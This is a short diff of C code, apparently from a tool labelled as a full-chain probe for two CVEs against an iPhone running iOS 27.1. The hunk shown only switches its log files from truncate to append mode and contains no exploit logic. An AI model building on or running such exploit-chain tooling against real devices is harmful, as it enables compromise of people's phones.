@@ -93583,13 +93583,21 @@ static void *worker_thread(void *arg) {
     char logpath[512];
     snprintf(logpath, sizeof(logpath), "%s/Documents/ave_%d.txt",
              getenv("HOME") ? getenv("HOME") : "/tmp", getpid());
+#ifdef APP_MODE
+    g_log = fopen(logpath, "a");
+#else
     g_log = fopen(logpath, "w");
+#endif
     /* Also write to fixed name for backward compat */
     char logpath2[512];
     snprintf(logpath2, sizeof(logpath2), "%s/Documents/ave_full_chain.txt",
              getenv("HOME") ? getenv("HOME") : "/tmp");
+#ifdef APP_MODE
+    FILE *f2 = fopen(logpath2, "a");
+#else
     FILE *f2 = fopen(logpath2, "w");
-    if (f2) fclose(f2); /* truncate old */
+#endif
+    if (f2) fclose(f2);
 
     rlog("=== CVE-2026-114025 + CVE-2026-112465 Full Chain Probe ===\n");
     rlog("Target: iPhone Duo (A20 Pro, iOS 27.1)\n");
